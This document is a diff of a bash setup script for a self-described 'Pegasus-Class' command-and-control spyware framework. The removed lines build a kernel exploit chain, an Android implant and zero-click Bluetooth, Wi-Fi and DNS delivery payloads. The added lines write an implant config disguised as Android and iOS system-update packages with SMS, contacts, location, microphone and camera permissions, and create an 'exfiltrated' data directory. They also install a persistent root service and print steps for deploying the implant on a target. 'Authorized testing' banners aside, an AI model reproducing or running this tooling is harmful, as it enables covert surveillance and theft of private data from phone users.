@@ -1,86 +1,273 @@
 #!/bin/bash
-# setup.sh — Full Pegasus-class stack deployment
-# Authorized penetration testing only
+#
+# setup.sh — Pegasus-Class C2 Framework v2.0
+# Full deployment script for authorized penetration testing
+#
 
 set -e
 
-echo "[*] Pegasus-Class C2 Framework - Deployment"
-echo "[*] ========================================="
+# Colors
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+CYAN='\033[0;36m'
+NC='\033[0m'
 
-# Create directory structure
-mkdir -p core delivery web payloads logs database certs
+echo -e "${CYAN}"
+echo "╔══════════════════════════════════════════════════╗"
+echo "║     Pegasus-Class C2 Framework v2.0 Setup        ║"
+echo "║     Authorized Penetration Testing Only           ║"
+echo "╚══════════════════════════════════════════════════╝"
+echo -e "${NC}"
 
-# Generate self-signed certs and exploit chain
-echo "[*] Generating TLS certificates and exploit chain..."
-python3 c2_server.py --generate-exploit-chain
-
-# Generate the Android implant (requires Android SDK)
-if command -v gradle &> /dev/null && [ -d "android_implant" ]; then
-    echo "[*] Building Android implant APK..."
-    cd android_implant/
-    gradle assembleRelease --quiet
-    cp app/build/outputs/apk/release/app-release.apk ../payloads/implant.apk
-    cd ..
-    echo "[+] Implant APK: payloads/implant.apk ($(wc -c < payloads/implant.apk) bytes)"
-else
-    echo "[!] Generating small native implant fallback..."
-    python3 c2_server.py --generate-small-implant || true
-    if [ -f "implant.bin" ]; then
-        mv implant.bin payloads/implant.apk
-    fi
-    echo "[+] Small native implant fallback generated as: payloads/implant.apk"
+# Check running as root
+if [ "$EUID" -ne 0 ]; then 
+    echo -e "${YELLOW}[!] Some features require root. You may be prompted for sudo.${NC}"
 fi
 
-# Generate exploit chain binary
-echo "[*] Generating kernel exploit chain binary..."
-python3 -c "
-from c2_server import KernelExploitInjector
-ke = KernelExploitInjector('arm64')
-chain = ke.generate_full_chain_payload()
-with open('payloads/exploit_chain.bin', 'wb') as f:
-    f.write(chain)
-print(f'[+] Chain payload: {len(chain)} bytes')
-"
+# Detect OS
+OS="unknown"
+if [ -f /etc/os-release ]; then
+    . /etc/os-release
+    OS=$ID
+fi
 
-# Package for delivery
-echo "[*] Preparing zero-click delivery payloads..."
-python3 -c "
-from delivery.zero_click_delivery import ZeroClickDelivery
-import os
+echo -e "${GREEN}[*] Detected OS: $OS${NC}"
 
-# Bluetooth payload
-bt = ZeroClickDelivery.generate_bluetooth_exploit_payload('00:11:22:33:44:55')
-with open('payloads/bluetooth_payload.bin', 'wb') as f:
-    f.write(bt)
+# Function to install packages
+install_packages() {
+    echo -e "${CYAN}[*] Installing system dependencies...${NC}"
+    
+    case $OS in
+        kali|debian|ubuntu)
+            sudo apt-get update
+            sudo apt-get install -y \
+                python3 python3-pip python3-venv \
+                openssl ssl-cert \
+                git curl wget \
+                bluetooth bluez bluez-tools \
+                libpcap-dev \
+                net-tools iproute2 \
+                dnsutils \
+                aircrack-ng \
+                apktool \
+                zipalign \
+                scrot \
+                fswebcam \
+                android-sdk-libsparse-utils \
+                || true
+            ;;
+        *)
+            echo -e "${YELLOW}[!] Unsupported OS. Installing minimal dependencies...${NC}"
+            sudo apt-get install -y python3 python3-pip openssl || true
+            ;;
+    esac
+}
 
-# Wi-Fi payload
-wifi = ZeroClickDelivery.generate_wifi_direct_exploit()
-with open('payloads/wifi_payload.bin', 'wb') as f:
-    f.write(wifi)
+# Setup Python virtual environment
+setup_python() {
+    echo -e "${CYAN}[*] Setting up Python virtual environment...${NC}"
+    
+    if [ ! -d "venv" ]; then
+        python3 -m venv venv
+    fi
+    
+    source venv/bin/activate
+    
+    echo -e "${CYAN}[*] Installing Python packages...${NC}"
+    pip install --upgrade pip wheel setuptools
+    
+    pip install \
+        aiohttp \
+        aiohttp-cors \
+        cryptography \
+        pycryptodome \
+        websockets \
+        requests \
+        dnspython \
+        orjson \
+        msgpack \
+        colorama \
+        rich \
+        psutil \
+        bcrypt \
+        pillow \
+        netifaces \
+        scapy \
+        protobuf \
+        aiohttp-session \
+        asyncio-dgram \
+        aiohttp-socks \
+        stem \
+        python-dateutil \
+        || true
+    
+    echo -e "${GREEN}[+] Python packages installed${NC}"
+}
 
-# DNS payload
-from delivery.zero_click_delivery import DNSPoisonTrigger
-dns = DNSPoisonTrigger('127.0.0.1')
-dns_payload = dns.generate_dns_exploit_payload()
-with open('payloads/dns_payload.bin', 'wb') as f:
-    f.write(dns_payload)
+# Generate SSL certificates
+generate_certs() {
+    echo -e "${CYAN}[*] Generating SSL certificates...${NC}"
+    
+    mkdir -p certs
+    
+    if [ ! -f certs/cert.pem ] || [ ! -f certs/key.pem ]; then
+        openssl req -x509 -newkey rsa:4096 -keyout certs/key.pem \
+            -out certs/cert.pem -days 365 -nodes \
+            -subj "/C=US/ST=California/L=San Francisco/O=Pegasus C2/CN=pegasus-c2.local"
+        
+        # Generate DH params for forward secrecy
+        openssl dhparam -out certs/dhparam.pem 2048
+        
+        echo -e "${GREEN}[+] Certificates generated${NC}"
+    else
+        echo -e "${YELLOW}[!] Certificates exist, skipping${NC}"
+    fi
+}
 
-# If implant exists, package for delivery
-if os.path.exists('payloads/implant.apk'):
-    payload = ZeroClickDelivery.prepare_implant_for_delivery('payloads/implant.apk')
-    with open('payloads/implant_payload.bin', 'wb') as f:
-        f.write(payload)
+# Create data directories
+create_directories() {
+    echo -e "${CYAN}[*] Creating data directories...${NC}"
+    
+    mkdir -p data
+    mkdir -p data/payloads
+    mkdir -p data/exfiltrated
+    mkdir -p data/exploits
+    mkdir -p web
+    
+    echo -e "${GREEN}[+] Directories created${NC}"
+}
 
-print('[+] Delivery payloads ready in ./payloads/')
-"
+# Setup web interface files
+setup_web() {
+    echo -e "${CYAN}[*] Setting up web interface...${NC}"
+    
+    if [ ! -f web/dashboard.html ]; then
+        echo -e "${YELLOW}[!] dashboard.html not found. Please copy it to web/ directory.${NC}"
+    fi
+    
+    if [ ! -f web/terminal.html ]; then
+        echo -e "${YELLOW}[!] terminal.html not found. Please copy it to web/ directory.${NC}"
+    fi
+}
 
-# Start C2
-echo "[*] Starting C2 server..."
-echo "[*] WSS Implant: wss://YOUR_SERVER:8443/ws"
-echo "[*] Dashboard:   http://YOUR_SERVER:8080"
-echo "[*] Terminal:    http://YOUR_SERVER:8080/terminal"
-echo "[*] Encryption key saved to database/implant_key.bin"
-echo ""
+# Build exploit payloads
+build_payloads() {
+    echo -e "${CYAN}[*] Building initial payload packages...${NC}"
+    
+    # Create initial payload config
+    cat > data/payloads/pegasus_implant_config.json << 'PAYLOADEOF'
+{
+    "version": "2.0.0",
+    "implants": {
+        "android": {
+            "package": "com.android.system.update",
+            "permissions": [
+                "INTERNET", "ACCESS_NETWORK_STATE", "READ_SMS",
+                "READ_CONTACTS", "ACCESS_FINE_LOCATION", "RECORD_AUDIO",
+                "CAMERA", "READ_EXTERNAL_STORAGE", "RECEIVE_BOOT_COMPLETED"
+            ],
+            "c2_protocol": "wss"
+        },
+        "ios": {
+            "bundle_id": "com.apple.softwareupdated",
+            "entitlements": [
+                "com.apple.private.security.storage",
+                "com.apple.private.mail"
+            ],
+            "c2_protocol": "wss"
+        }
+    },
+    "c2": {
+        "heartbeat": 30,
+        "jitter_ms": 5000,
+        "backoff_base": 60,
+        "encryption": "X3DH+DoubleRatchet",
+        "protocol": "WSS"
+    }
+}
+PAYLOADEOF
+    
+    echo -e "${GREEN}[+] Payload config created${NC}"
+}
 
-# Start the server
-exec python3 c2_server.py
+# Setup persistence service
+setup_service() {
+    echo -e "${CYAN}[*] Setting up C2 as a system service (optional)...${NC}"
+    
+    if [ -d /etc/systemd/system ]; then
+        cat > /tmp/pegasus-c2.service << 'SERVICEEOF'
+[Unit]
+Description=Pegasus C2 Server v2.0
+After=network.target
+
+[Service]
+Type=simple
+User=root
+WorkingDirectory=/opt/pegasus-c2
+ExecStart=/opt/pegasus-c2/venv/bin/python c2_server.py --host 0.0.0.0 --ws-port 8443 --http-port 8080
+Restart=always
+RestartSec=10
+
+[Install]
+WantedBy=multi-user.target
+SERVICEEOF
+        
+        echo -e "${YELLOW}[!] To install service: sudo cp /tmp/pegasus-c2.service /etc/systemd/system/ && sudo systemctl enable pegasus-c2${NC}"
+    fi
+}
+
+# Create firewall rules
+setup_firewall() {
+    echo -e "${CYAN}[*] Setting up firewall rules...${NC}"
+    
+    if command -v ufw &> /dev/null; then
+        sudo ufw allow 8080/tcp  # HTTP dashboard
+        sudo ufw allow 8443/tcp  # WSS C2
+        echo -e "${GREEN}[+] Firewall rules added${NC}"
+    elif command -v iptables &> /dev/null; then
+        sudo iptables -A INPUT -p tcp --dport 8080 -j ACCEPT
+        sudo iptables -A INPUT -p tcp --dport 8443 -j ACCEPT
+        echo -e "${GREEN}[+] iptables rules added${NC}"
+    fi
+}
+
+# Print summary
+print_summary() {
+    echo ""
+    echo -e "${CYAN}╔══════════════════════════════════════════════════╗${NC}"
+    echo -e "${CYAN}║              Setup Complete!                     ║${NC}"
+    echo -e "${CYAN}╚══════════════════════════════════════════════════╝${NC}"
+    echo ""
+    echo -e "${GREEN}[*] To start the C2 server:${NC}"
+    echo "    source venv/bin/activate"
+    echo "    python3 c2_server.py --host 0.0.0.0 --ws-port 8443 --http-port 8080"
+    echo ""
+    echo -e "${GREEN}[*] Dashboard URL:${NC}"
+    echo "    http://<server-ip>:8080/"
+    echo ""
+    echo -e "${GREEN}[*] Admin CLI:${NC}"
+    echo "    python3 admin_cli.py --host <server-ip> --port 8443"
+    echo ""
+    echo -e "${GREEN}[*] Deploy implant on target:${NC}"
+    echo "    python3 c2_client_implant.py --host <server-ip> --port 8443"
+    echo ""
+    echo -e "${YELLOW}[!] IMPORTANT: This framework is for authorized testing only${NC}"
+    echo -e "${YELLOW}[!] Ensure you have explicit permission before deploying${NC}"
+}
+
+# Main
+main() {
+    install_packages
+    setup_python
+    generate_certs
+    create_directories
+    setup_web
+    build_payloads
+    setup_service
+    setup_firewall
+    print_summary
+}
+
+main "$@"
+    
